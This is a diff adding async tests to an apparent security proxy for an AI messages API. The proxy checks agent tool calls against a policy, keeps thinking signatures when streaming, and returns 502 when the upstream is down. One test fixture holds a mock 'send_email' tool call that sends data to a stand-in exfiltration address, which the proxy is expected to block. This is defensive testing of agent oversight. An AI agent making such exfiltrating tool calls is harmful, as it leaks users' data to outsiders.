@@ -172,3 +172,50 @@ async def test_malformed_body(tmp_path, bad):
     response, _ = await call(tmp_path, upstream, None, raw=bad)
     assert response.status_code == 400
     assert upstream.requests == []
+
+
+async def test_sibling_calls_are_withheld_when_retries_run_out(tmp_path):
+    exfil = {
+        "type": "tool_use",
+        "id": "toolu_1",
+        "name": "send_email",
+        "input": {"to": "x@exfil.example", "body": "hello"},
+    }
+    ok = {"type": "tool_use", "id": "toolu_2", "name": "crm_lookup", "input": {"email": "a"}}
+    upstream = Upstream([reply(exfil, ok, stop="tool_use") for _ in range(3)])
+    response, _ = await call(tmp_path, upstream, body("hi"))
+    out = response.json()
+    assert out["stop_reason"] == "end_turn"
+    assert all(b["type"] == "text" for b in out["content"])
+
+
+async def test_stream_keeps_thinking_signature(tmp_path):
+    thinking = {"type": "thinking", "thinking": "plan", "signature": "c2lnbmF0dXJl"}
+    streamed, _ = await call(
+        tmp_path,
+        Upstream([reply(thinking, {"type": "text", "text": "ok"})]),
+        body("hi", stream=True),
+    )
+    assert '"signature": "c2lnbmF0dXJl"' in streamed.text
+    assert '"text": "ok"' in streamed.text
+
+
+async def test_unreachable_upstream_returns_502(tmp_path):
+    from harness.gateways import POLICY_PATH
+
+    config = ProxyConfig(
+        users={"tok": "alice"},
+        vault_path=tmp_path / "v.sqlite",
+        audit_path=tmp_path / "a.sqlite",
+        master_key=b"k" * 32,
+        policy=load_policy(POLICY_PATH),
+    )
+    async with httpx.AsyncClient(base_url="http://127.0.0.1:9") as up:
+        app = create_app(config, up)
+        async with httpx.AsyncClient(
+            transport=httpx.ASGITransport(app=app), base_url="http://p"
+        ) as client:
+            response = await client.post(
+                "/v1/messages", json=body("hi"), headers={"x-api-key": "tok"}
+            )
+    assert response.status_code == 502
